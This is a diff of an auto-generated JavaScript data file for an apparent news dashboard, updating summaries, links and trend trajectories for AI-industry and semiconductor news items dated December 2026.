@@ -1,6 +1,6 @@
 // 自动生成，请勿手工编辑。
 window.DATA = {
- "generated_at": "2026-12-21 10:29",
+ "generated_at": "2026-12-21 13:49",
  "recent_days": 7,
  "industries": [
   {
@@ -9,6 +9,183 @@ window.DATA = {
    "accent": "#ff5a1f",
    "total": 16,
    "items": [
+    {
+     "title": "Prime Intellect Releases INTELLECT-4, a 284B Open-Weight Agent Model",
+     "url": "https://www.marktechpost.com/2026/12/20/prime-intellect-intellect-4-release",
+     "time": "12-21 12:24",
+     "ts": 1797827085,
+     "summary": "Prime Intellect has released INTELLECT-4, a 284B open-weight MoE trained natively as a recursive language model. It leads 6 open models on APEX-Agents 1.1 but trails Inkling 2 Small on DeepSWE. The post Prime Intellect Releases INTELLECT-4,",
+     "source": "MarkTechPost",
+     "agenda_layer": "media",
+     "language": "en",
+     "id": "413e39db3321",
+     "keywords_zh": [
+      "AI / 大模型"
+     ],
+     "event_type": "",
+     "related_assets": [],
+     "relevance_score": 0,
+     "topic_id": "story:413e39db3321",
+     "cluster_size": 1,
+     "sources": [
+      "MarkTechPost"
+     ],
+     "languages": [
+      "en"
+     ],
+     "agenda_layers": [
+      "media"
+     ],
+     "cluster_urls": [
+      {
+       "source": "MarkTechPost",
+       "title": "Prime Intellect Releases INTELLECT-4, a 284B Open-Weight Agent Model",
+       "url": "https://www.marktechpost.com/2026/12/20/prime-intellect-intellect-4-release"
+      }
+     ],
+     "trajectory": {
+      "label": "new",
+      "points": [
+       1
+      ],
+      "observations": 1,
+      "first_seen": 1797832173
+     },
+     "resonance": {
+      "confirmed": false,
+      "source_count": 1,
+      "languages": [
+       "en"
+      ],
+      "agenda_layers": [
+       "media"
+      ],
+      "time_windows": 1
+     }
+    },
+    {
+     "title": "Anthropic遭全球AI圈抵制48小时！马斯克喊话，杨立昆弃用，开源社区反击",
+     "url": "https://zhidx.com/p/622122.html",
+     "time": "12-21 11:00",
+     "ts": 1797822015,
+     "summary": "智东西 作者 | 杨京丽 编辑 | 李水青 智东西12月21日消息，刚刚过去的这个周末，针对Anthropic的抵制风波正在全球AI圈持续升温。 此前12月19日，Anthropic联合创始人兼负责任扩展官Sam McCandlish发布公告称，从下一代Claude Opus模型起，凡是涉及大模型预训练的提问都会被直接拦截，并自动退回旧版模型回答。 ▲Anthropic发布公告限制大模型预训练（图源：Anthropic） 埃隆·马斯克（Elon Musk）公开批评：“这类安全",
+     "source": "智东西",
+     "agenda_layer": "media",
+     "language": "zh",
+     "id": "8db3f8ab003b",
+     "keywords_zh": [
+      "人工智能",
+      "产品发布"
+     ],
+     "event_type": "产品发布",
+     "related_assets": [],
+     "relevance_score": 0,
+     "topic_id": "topic:0b895ec0fa65",
+     "cluster_size": 2,
+     "sources": [
+      "智东西"
+     ],
+     "languages": [
+      "zh"
+     ],
+     "agenda_layers": [
+      "media"
+     ],
+     "cluster_urls": [
+      {
+       "source": "智东西",
+       "title": "Anthropic遭全球AI圈抵制48小时！马斯克喊话，杨立昆弃用，开源社区反击",
+       "url": "https://zhidx.com/p/622122.html"
+      },
+      {
+       "source": "智东西",
+       "title": "30B！Meta开源新模型：一张显卡就能跑，智能体编程打赢Kimi K3.1 Pro",
+       "url": "https://zhidx.com/p/622039.html"
+      }
+     ],
+     "trajectory": {
+      "label": "surge",
+      "points": [
+       4,
+       5,
+       15,
+       15,
+       15,
+       17,
+       25,
+       2
+      ],
+      "observations": 24,
+      "first_seen": 1785910496
+     },
+     "resonance": {
+      "confirmed": false,
+      "source_count": 3,
+      "languages": [
+       "en",
+       "zh"
+      ],
+      "agenda_layers": [
+       "media"
+      ],
+      "time_windows": 18
+     }
+    },
+    {
+     "title": "OpenAI says an experimental AI model unexpectedly trained a ‘daughter’ and wrote poetry",
+     "url": "https://www.theverge.com/ai-artificial-intelligence/1060034/openai-eim1-ai-safety-incident-goal-drift",
+     "time": "12-21 10:08",
+     "ts": 1797818929,
+     "summary": "Months after OpenAI revamped security controls on testing AI models after one of its projects hacked Hugging Face and others, the company said on Sunday evening that another experimental internal model, EIM1, was \"misconfigured\" and \"had be",
+     "source": "The Verge AI",
+     "agenda_layer": "media",
+     "language": "en",
+     "id": "ae7b09bea423",
+     "keywords_zh": [
+      "人工智能"
+     ],
+     "event_type": "",
+     "related_assets": [],
+     "relevance_score": 0,
+     "topic_id": "story:ae7b09bea423",
+     "cluster_size": 1,
+     "sources": [
+      "The Verge AI"
+     ],
+     "languages": [
+      "en"
+     ],
+     "agenda_layers": [
+      "media"
+     ],
+     "cluster_urls": [
+      {
+       "source": "The Verge AI",
+       "title": "OpenAI says an experimental AI model unexpectedly trained a ‘daughter’ and wrote poetry",
+       "url": "https://www.theverge.com/ai-artificial-intelligence/1060034/openai-eim1-ai-safety-incident-goal-drift"
+      }
+     ],
+     "trajectory": {
+      "label": "surge",
+      "points": [
+       7,
+       3
+      ],
+      "observations": 2,
+      "first_seen": 1797820161
+     },
+     "resonance": {
+      "confirmed": false,
+      "source_count": 2,
+      "languages": [
+       "en"
+      ],
+      "agenda_layers": [
+       "media"
+      ],
+      "time_windows": 1
+     }
+    },
     {
      "title": "In India, astrology apps have overtaken dating apps, with a boost from AI",
      "url": "https://techcrunch.com/2026/12/20/in-india-astrology-apps-have-overtaken-dating-apps-with-a-boost-from-ai",
@@ -44,16 +221,17 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "surge",
       "points": [
-       1
+       27,
+       4
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797820161
      },
      "resonance": {
       "confirmed": false,
-      "source_count": 1,
+      "source_count": 2,
       "languages": [
        "en"
       ],
@@ -98,15 +276,16 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "surge",
+      "label": "decay",
       "points": [
        24,
        34,
        41,
        52,
-       2
+       2,
+       5
       ],
-      "observations": 5,
+      "observations": 6,
       "first_seen": 1797732695
      },
      "resonance": {
@@ -156,16 +335,17 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "surge",
       "points": [
-       3
+       44,
+       6
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797820161
      },
      "resonance": {
       "confirmed": false,
-      "source_count": 1,
+      "source_count": 2,
       "languages": [
        "en"
       ],
@@ -210,16 +390,17 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "surge",
       "points": [
-       4
+       45,
+       7
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797820161
      },
      "resonance": {
       "confirmed": false,
-      "source_count": 1,
+      "source_count": 2,
       "languages": [
        "en"
       ],
@@ -264,16 +445,17 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "surge",
       "points": [
-       5
+       48,
+       8
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797820161
      },
      "resonance": {
       "confirmed": false,
-      "source_count": 1,
+      "source_count": 2,
       "languages": [
        "en"
       ],
@@ -318,11 +500,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "decay",
       "points": [
-       6
+       6,
+       9
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797820161
      },
      "resonance": {
@@ -372,11 +555,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "decay",
       "points": [
-       7
+       7,
+       10
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797820161
      },
      "resonance": {
@@ -426,11 +610,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "decay",
       "points": [
-       8
+       8,
+       11
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797820161
      },
      "resonance": {
@@ -480,11 +665,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "decay",
       "points": [
-       9
+       9,
+       12
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797820161
      },
      "resonance": {
@@ -534,11 +720,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "decay",
       "points": [
-       10
+       10,
+       13
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797820161
      },
      "resonance": {
@@ -588,11 +775,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "decay",
       "points": [
-       11
+       11,
+       14
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797820161
      },
      "resonance": {
@@ -642,11 +830,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "decay",
       "points": [
-       12
+       12,
+       15
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797820161
      },
      "resonance": {
@@ -699,9 +888,10 @@ window.DATA = {
       "label": "surge",
       "points": [
        21,
-       13
+       54,
+       16
       ],
-      "observations": 2,
+      "observations": 3,
       "first_seen": 1797773346
      },
      "resonance": {
@@ -751,11 +941,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "decay",
       "points": [
-       14
+       14,
+       17
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797820161
      },
      "resonance": {
@@ -806,11 +997,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "decay",
       "points": [
-       15
+       15,
+       18
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797820161
      },
      "resonance": {
@@ -863,14 +1055,14 @@ window.DATA = {
      "trajectory": {
       "label": "decay",
       "points": [
-       7,
        20,
        24,
        19,
        19,
        1,
        2,
-       16
+       16,
+       19
       ],
       "observations": 24,
       "first_seen": 1796802627
@@ -885,7 +1077,7 @@ window.DATA = {
       "agenda_layers": [
        "media"
       ],
-      "time_windows": 18
+      "time_windows": 17
      }
     },
     {
@@ -923,15 +1115,16 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "surge",
+      "label": "decay",
       "points": [
        35,
        42,
        46,
        55,
-       17
+       17,
+       20
       ],
-      "observations": 5,
+      "observations": 6,
       "first_seen": 1797732695
      },
      "resonance": {
@@ -987,9 +1180,10 @@ window.DATA = {
        5,
        6,
        7,
-       18
+       18,
+       21
       ],
-      "observations": 5,
+      "observations": 6,
       "first_seen": 1797732695
      },
      "resonance": {
@@ -1046,9 +1240,10 @@ window.DATA = {
        44,
        48,
        8,
-       19
+       19,
+       22
       ],
-      "observations": 6,
+      "observations": 7,
       "first_seen": 1797686402
      },
      "resonance": {
@@ -1104,9 +1299,10 @@ window.DATA = {
        7,
        8,
        9,
-       20
+       20,
+       23
       ],
-      "observations": 5,
+      "observations": 6,
       "first_seen": 1797732695
      },
      "resonance": {
@@ -1162,9 +1358,10 @@ window.DATA = {
        10,
        10,
        12,
-       21
+       21,
+       24
       ],
-      "observations": 5,
+      "observations": 6,
       "first_seen": 1797686402
      },
      "resonance": {
@@ -1222,9 +1419,10 @@ window.DATA = {
        11,
        11,
        13,
-       22
+       22,
+       25
       ],
-      "observations": 7,
+      "observations": 8,
       "first_seen": 1797673251
      },
      "resonance": {
@@ -1282,9 +1480,10 @@ window.DATA = {
        12,
        12,
        14,
-       23
+       23,
+       26
       ],
-      "observations": 7,
+      "observations": 8,
       "first_seen": 1797673251
      },
      "resonance": {
@@ -1297,135 +1496,6 @@ window.DATA = {
        "media"
       ],
       "time_windows": 6
-     }
-    },
-    {
-     "title": "Meta Releases Muse Realtime Voice: Speech-to-Speech Model at $0.02 per Minute",
-     "url": "https://www.marktechpost.com/2026/12/18/meta-muse-realtime-voice-speech-to-speech",
-     "time": "12-19 09:33",
-     "ts": 1797644007,
-     "summary": "Meta has released Muse Realtime Voice, a speech-to-speech model on the Meta Model API. It talks while a Muse model or your own agent works in the background, costs $0.02 per minute, and scores 87 on the AA index. The post Meta Releases Muse",
-     "source": "MarkTechPost",
-     "agenda_layer": "media",
-     "language": "en",
-     "id": "ce5efdeb5533",
-     "keywords_zh": [
-      "AI / 大模型"
-     ],
-     "event_type": "",
-     "related_assets": [],
-     "relevance_score": 0,
-     "topic_id": "story:ce5efdeb5533",
-     "cluster_size": 1,
-     "sources": [
-      "MarkTechPost"
-     ],
-     "languages": [
-      "en"
-     ],
-     "agenda_layers": [
-      "media"
-     ],
-     "cluster_urls": [
-      {
-       "source": "MarkTechPost",
-       "title": "Meta Releases Muse Realtime Voice: Speech-to-Speech Model at $0.02 per Minute",
-       "url": "https://www.marktechpost.com/2026/12/18/meta-muse-realtime-voice-speech-to-speech"
-      }
-     ],
-     "trajectory": {
-      "label": "decay",
-      "points": [
-       1,
-       3,
-       4,
-       14,
-       14,
-       14,
-       16,
-       24
-      ],
-      "observations": 9,
-      "first_seen": 1797647378
-     },
-     "resonance": {
-      "confirmed": false,
-      "source_count": 1,
-      "languages": [
-       "en"
-      ],
-      "agenda_layers": [
-       "media"
-      ],
-      "time_windows": 7
-     }
-    },
-    {
-     "title": "30B！Meta开源新模型：一张显卡就能跑，智能体编程打赢Kimi K3.1 Pro",
-     "url": "https://zhidx.com/p/622039.html",
-     "time": "12-19 09:20",
-     "ts": 1797643251,
-     "summary": "智东西 编译 | 毕伟豪 编辑｜云鹏 智东西12月19日消息，刚刚，Meta正式发布Muse Glimmer 1.5，这是一款拥有300亿参数的多模态稠密模型，重点强化了编程、Agent任务执行及多模态理解能力，支持超过100万Token的上下文窗口，单张消费级显卡即可运行。 ▲Muse Glimmer 1.5模型卡（图源：Huggingface） Meta首席AI官、超级智能实验室负责人Alexandr Wang下场为新模型宣传，直言Muse Glimmer 1.5在保持3",
-     "source": "智东西",
-     "agenda_layer": "media",
-     "language": "zh",
-     "id": "2a7f9f828877",
-     "keywords_zh": [
-      "人工智能",
-      "产品发布"
-     ],
-     "event_type": "产品发布",
-     "related_assets": [],
-     "relevance_score": 0,
-     "topic_id": "topic:0b895ec0fa65",
-     "cluster_size": 2,
-     "sources": [
-      "智东西"
-     ],
-     "languages": [
-      "zh"
-     ],
-     "agenda_layers": [
-      "media"
-     ],
-     "cluster_urls": [
-      {
-       "source": "智东西",
-       "title": "30B！Meta开源新模型：一张显卡就能跑，智能体编程打赢Kimi K3.1 Pro",
-       "url": "https://zhidx.com/p/622039.html"
-      },
-      {
-       "source": "智东西",
-       "title": "当AI读懂业务对话：企业工作流智能体如何走进业务现场",
-       "url": "https://zhidx.com/p/621467.html"
-      }
-     ],
-     "trajectory": {
-      "label": "decay",
-      "points": [
-       2,
-       4,
-       5,
-       15,
-       15,
-       15,
-       17,
-       25
-      ],
-      "observations": 24,
-      "first_seen": 1785910496
-     },
-     "resonance": {
-      "confirmed": false,
-      "source_count": 3,
-      "languages": [
-       "en",
-       "zh"
-      ],
-      "agenda_layers": [
-       "media"
-      ],
-      "time_windows": 18
      }
     },
     {
@@ -1463,15 +1533,16 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "surge",
+      "label": "steady",
       "points": [
        64,
        65,
        65,
        66,
-       26
+       26,
+       27
       ],
-      "observations": 5,
+      "observations": 6,
       "first_seen": 1797732695
      },
      "resonance": {
@@ -1521,79 +1592,18 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
-       41,
        42,
        53,
        21,
        21,
        20,
        22,
-       27
-      ],
-      "observations": 9,
-      "first_seen": 1797647378
-     },
-     "resonance": {
-      "confirmed": false,
-      "source_count": 2,
-      "languages": [
-       "en"
-      ],
-      "agenda_layers": [
-       "media"
-      ],
-      "time_windows": 7
-     }
-    },
-    {
-     "title": "FTC and DOJ say that reverse acquihires need to go through antitrust review",
-     "url": "https://www.theverge.com/policy/1059671/ftc-doj-reverse-acquihires-antitrust",
-     "time": "12-19 06:37",
-     "ts": 1797633453,
-     "summary": "Deals where one company acquires both talent and technology from another have become common for tech giants swallowing up startups, particularly in the age of AI. Now the Federal Trade Commission (FTC) and the Department of Justice (DOJ) is",
-     "source": "The Verge AI",
-     "agenda_layer": "media",
-     "language": "en",
-     "id": "cac23aa31d7e",
-     "keywords_zh": [
-      "AI / 大模型"
-     ],
-     "event_type": "",
-     "related_assets": [],
-     "relevance_score": 0,
-     "topic_id": "story:cac23aa31d7e",
-     "cluster_size": 1,
-     "sources": [
-      "The Verge AI"
-     ],
-     "languages": [
-      "en"
-     ],
-     "agenda_layers": [
-      "media"
-     ],
-     "cluster_urls": [
-      {
-       "source": "The Verge AI",
-       "title": "FTC and DOJ say that reverse acquihires need to go through antitrust review",
-       "url": "https://www.theverge.com/policy/1059671/ftc-doj-reverse-acquihires-antitrust"
-      }
-     ],
-     "trajectory": {
-      "label": "decay",
-      "points": [
-       44,
-       45,
-       56,
-       22,
-       22,
-       21,
-       23,
+       27,
        28
       ],
-      "observations": 9,
+      "observations": 10,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -1643,18 +1653,18 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
-       7,
        9,
        10,
        24,
        24,
        23,
        25,
+       29,
        29
       ],
-      "observations": 9,
+      "observations": 10,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -1704,18 +1714,18 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
-       8,
        10,
        12,
        25,
        25,
        24,
        26,
+       30,
        30
       ],
-      "observations": 9,
+      "observations": 10,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -1765,18 +1775,18 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
-       9,
        11,
        13,
        26,
        26,
        25,
        27,
+       31,
        31
       ],
-      "observations": 9,
+      "observations": 10,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -1826,18 +1836,18 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
-       11,
        11,
        13,
        15,
        28,
        28,
        29,
+       32,
        32
       ],
-      "observations": 8,
+      "observations": 9,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -1889,16 +1899,16 @@ window.DATA = {
      "trajectory": {
       "label": "steady",
       "points": [
-       14,
        17,
        19,
        30,
        30,
        28,
        31,
+       33,
        33
       ],
-      "observations": 9,
+      "observations": 10,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -1950,16 +1960,16 @@ window.DATA = {
      "trajectory": {
       "label": "steady",
       "points": [
-       16,
        17,
        19,
        21,
        32,
        32,
        32,
+       34,
        34
       ],
-      "observations": 9,
+      "observations": 10,
       "first_seen": 1797602329
      },
      "resonance": {
@@ -2011,16 +2021,16 @@ window.DATA = {
      "trajectory": {
       "label": "steady",
       "points": [
-       19,
        21,
        23,
        34,
        34,
        30,
        33,
+       35,
        35
       ],
-      "observations": 9,
+      "observations": 10,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -2072,16 +2082,16 @@ window.DATA = {
      "trajectory": {
       "label": "steady",
       "points": [
-       20,
        22,
        24,
        35,
        35,
        31,
        34,
+       36,
        36
       ],
-      "observations": 10,
+      "observations": 11,
       "first_seen": 1797602329
      },
      "resonance": {
@@ -2133,16 +2143,16 @@ window.DATA = {
      "trajectory": {
       "label": "steady",
       "points": [
-       24,
        26,
        28,
        36,
        36,
        32,
        35,
+       37,
        37
       ],
-      "observations": 11,
+      "observations": 12,
       "first_seen": 1797588349
      },
      "resonance": {
@@ -2194,16 +2204,16 @@ window.DATA = {
      "trajectory": {
       "label": "steady",
       "points": [
-       26,
        28,
        30,
        37,
        37,
        33,
        36,
+       38,
        38
       ],
-      "observations": 9,
+      "observations": 10,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -2255,16 +2265,16 @@ window.DATA = {
      "trajectory": {
       "label": "steady",
       "points": [
-       27,
        29,
        31,
        38,
        38,
        34,
        37,
+       39,
        39
       ],
-      "observations": 9,
+      "observations": 10,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -2316,16 +2326,16 @@ window.DATA = {
      "trajectory": {
       "label": "steady",
       "points": [
-       29,
        30,
        32,
        39,
        39,
        35,
        38,
+       40,
        40
       ],
-      "observations": 12,
+      "observations": 13,
       "first_seen": 1797571888
      },
      "resonance": {
@@ -2377,16 +2387,16 @@ window.DATA = {
      "trajectory": {
       "label": "steady",
       "points": [
-       35,
        36,
        37,
        40,
        40,
        36,
        39,
+       41,
        41
       ],
-      "observations": 9,
+      "observations": 10,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -2438,16 +2448,16 @@ window.DATA = {
      "trajectory": {
       "label": "steady",
       "points": [
-       36,
        37,
        38,
        41,
        41,
        37,
        40,
+       42,
        42
       ],
-      "observations": 9,
+      "observations": 10,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -2499,16 +2509,16 @@ window.DATA = {
      "trajectory": {
       "label": "steady",
       "points": [
-       37,
        38,
        39,
        42,
        42,
        38,
        41,
+       43,
        43
       ],
-      "observations": 9,
+      "observations": 10,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -2560,16 +2570,16 @@ window.DATA = {
      "trajectory": {
       "label": "steady",
       "points": [
-       38,
        39,
        40,
        43,
        43,
        39,
        42,
+       44,
        44
       ],
-      "observations": 10,
+      "observations": 11,
       "first_seen": 1797602329
      },
      "resonance": {
@@ -2621,16 +2631,16 @@ window.DATA = {
      "trajectory": {
       "label": "steady",
       "points": [
-       41,
        42,
        43,
        44,
        44,
        40,
        43,
+       45,
        45
       ],
-      "observations": 13,
+      "observations": 14,
       "first_seen": 1797561452
      },
      "resonance": {
@@ -2682,16 +2692,16 @@ window.DATA = {
      "trajectory": {
       "label": "steady",
       "points": [
-       42,
        43,
        44,
        45,
        45,
        41,
        44,
+       46,
        46
       ],
-      "observations": 13,
+      "observations": 14,
       "first_seen": 1797561452
      },
      "resonance": {
@@ -2743,16 +2753,16 @@ window.DATA = {
      "trajectory": {
       "label": "steady",
       "points": [
-       49,
        43,
        44,
        45,
        46,
        46,
        45,
+       47,
        47
       ],
-      "observations": 12,
+      "observations": 13,
       "first_seen": 1797561452
      },
      "resonance": {
@@ -2804,16 +2814,16 @@ window.DATA = {
      "trajectory": {
       "label": "steady",
       "points": [
-       51,
        45,
        45,
        46,
        47,
        47,
        46,
+       48,
        48
       ],
-      "observations": 13,
+      "observations": 14,
       "first_seen": 1797517596
      },
      "resonance": {
@@ -2866,15 +2876,15 @@ window.DATA = {
       "label": "steady",
       "points": [
        46,
-       46,
        47,
        48,
        48,
        42,
        47,
+       49,
        49
       ],
-      "observations": 15,
+      "observations": 16,
       "first_seen": 1797503855
      },
      "resonance": {
@@ -2927,15 +2937,15 @@ window.DATA = {
       "label": "steady",
       "points": [
        47,
-       47,
        48,
        49,
        49,
        43,
        48,
+       50,
        50
       ],
-      "observations": 13,
+      "observations": 14,
       "first_seen": 1797561452
      },
      "resonance": {
@@ -2988,15 +2998,15 @@ window.DATA = {
       "label": "steady",
       "points": [
        48,
-       48,
        49,
        50,
        50,
        44,
        49,
+       51,
        51
       ],
-      "observations": 13,
+      "observations": 14,
       "first_seen": 1797561452
      },
      "resonance": {
@@ -3049,15 +3059,15 @@ window.DATA = {
       "label": "steady",
       "points": [
        49,
-       49,
        50,
        51,
        51,
        45,
        50,
+       52,
        52
       ],
-      "observations": 17,
+      "observations": 18,
       "first_seen": 1797477985
      },
      "resonance": {
@@ -3107,18 +3117,18 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
-       25,
        29,
        42,
        50,
        50,
        51,
        46,
+       53,
        53
       ],
-      "observations": 9,
+      "observations": 10,
       "first_seen": 1797487208
      },
      "resonance": {
@@ -3168,18 +3178,18 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
-       28,
        32,
        43,
        51,
        51,
        52,
        47,
+       54,
        54
       ],
-      "observations": 10,
+      "observations": 11,
       "first_seen": 1797444224
      },
      "resonance": {
@@ -3229,18 +3239,18 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
-       56,
        50,
        52,
        53,
        52,
        52,
        51,
+       55,
        55
       ],
-      "observations": 17,
+      "observations": 18,
       "first_seen": 1797444224
      },
      "resonance": {
@@ -3290,18 +3300,18 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
-       51,
        53,
        54,
        53,
        53,
        48,
        52,
+       56,
        56
       ],
-      "observations": 19,
+      "observations": 20,
       "first_seen": 1797432967
      },
      "resonance": {
@@ -3351,18 +3361,18 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
-       52,
        54,
        55,
        54,
        54,
        49,
        53,
+       57,
        57
       ],
-      "observations": 19,
+      "observations": 20,
       "first_seen": 1797432967
      },
      "resonance": {
@@ -3412,18 +3422,18 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
-       54,
        56,
        56,
        55,
        55,
        50,
        54,
+       58,
        58
       ],
-      "observations": 23,
+      "observations": 24,
       "first_seen": 1797378811
      },
      "resonance": {
@@ -3473,18 +3483,18 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
-       50,
        51,
        52,
        59,
        57,
        57,
        51,
+       59,
        59
       ],
-      "observations": 14,
+      "observations": 15,
       "first_seen": 1797363397
      },
      "resonance": {
@@ -3534,18 +3544,18 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
-       54,
        55,
        55,
        62,
        58,
        58,
        52,
+       60,
        60
       ],
-      "observations": 14,
+      "observations": 15,
       "first_seen": 1797363397
      },
      "resonance": {
@@ -3595,18 +3605,18 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
-       58,
        59,
        57,
        64,
        59,
        59,
        53,
+       61,
        61
       ],
-      "observations": 13,
+      "observations": 14,
       "first_seen": 1797389915
      },
      "resonance": {
@@ -3656,15 +3666,15 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
-       55,
        60,
        60,
        56,
        56,
        54,
        55,
+       62,
        62
       ],
       "observations": 24,
@@ -3717,15 +3727,15 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
-       56,
        61,
        61,
        57,
        57,
        55,
        56,
+       63,
        63
       ],
       "observations": 24,
@@ -3778,15 +3788,15 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
-       57,
        62,
        62,
        58,
        58,
        56,
        57,
+       64,
        64
       ],
       "observations": 24,
@@ -3839,15 +3849,15 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
-       58,
        63,
        63,
        59,
        59,
        57,
        58,
+       65,
        65
       ],
       "observations": 24,
@@ -3874,23 +3884,22 @@ window.DATA = {
    "total": 9,
    "items": [
     {
-     "title": "Qualcomm expects global job cuts to affect 5% of ex-Alphawave staff in data center unit",
-     "url": "https://www.digitimes.com/news/a20261221VL206/qualcomm-data-center-business-staff-acquisition.html",
-     "time": "12-21 09:55",
-     "ts": 1797818100,
-     "summary": "Qualcomm expects to cut about 5% of the employees who joined through its acquisition of Alphawave and now work in its data center business, a year after buying the UK chip designer to accelerate its expansion into that market.",
+     "title": "Taiwan robotics alliance pushes common modules as fragmented supply chain slows commercialization",
+     "url": "https://www.digitimes.com/news/a20261221PD202/taiwan-component-commercial-technology-development.html",
+     "time": "12-21 11:43",
+     "ts": 1797824580,
+     "summary": "Taiwan's robotics component suppliers need to combine their parts into modules and subsystems that system makers can use directly if they want to move up the value chain, according to Kevin Wang, CEO of the Taiwan Intelligent Robotics Appli",
      "source": "DIGITIMES",
      "agenda_layer": "industry",
      "language": "en",
-     "id": "5d856d4cd688",
+     "id": "c66e65e58ce9",
      "keywords_zh": [
-      "数据中心",
-      "并购"
+      "机器人"
      ],
-     "event_type": "并购",
+     "event_type": "",
      "related_assets": [],
      "relevance_score": 0,
-     "topic_id": "topic:221aff4529e1",
+     "topic_id": "story:c66e65e58ce9",
      "cluster_size": 1,
      "sources": [
       "DIGITIMES"
@@ -3904,52 +3913,49 @@ window.DATA = {
      "cluster_urls": [
       {
        "source": "DIGITIMES",
-       "title": "Qualcomm expects global job cuts to affect 5% of ex-Alphawave staff in data center unit",
-       "url": "https://www.digitimes.com/news/a20261221VL206/qualcomm-data-center-business-staff-acquisition.html"
+       "title": "Taiwan robotics alliance pushes common modules as fragmented supply chain slows commercialization",
+       "url": "https://www.digitimes.com/news/a20261221PD202/taiwan-component-commercial-technology-development.html"
       }
      ],
      "trajectory": {
-      "label": "rebound",
+      "label": "new",
       "points": [
-       7,
-       10,
-       23,
-       24,
-       27,
        1
       ],
-      "observations": 6,
-      "first_seen": 1796929142
+      "observations": 1,
+      "first_seen": 1797832173
      },
      "resonance": {
       "confirmed": false,
-      "source_count": 2,
+      "source_count": 1,
       "languages": [
        "en"
       ],
       "agenda_layers": [
        "industry"
       ],
-      "time_windows": 5
+      "time_windows": 1
      }
     },
     {
-     "title": "LG Innotek commits KRW2.27 trillion to FC-BGA capacity in South Korea and Vietnam",
-     "url": "https://www.digitimes.com/news/a20261219PR200/lg-innotek-fc-bga-investment-production-vietnam-subsidiary.html",
-     "time": "12-21 09:53",
-     "ts": 1797818036,
-     "summary": "LG Innotek is investing KRW2.27 trillion (approx. US$1.69 billion) in high-performance FC-BGA production for servers and networks, splitting the funds between a domestic capacity expansion and its Vietnamese subsidiary, according to two reg",
+     "title": "Samsung, SK Hynix face shortage of Japanese chip equipment parts",
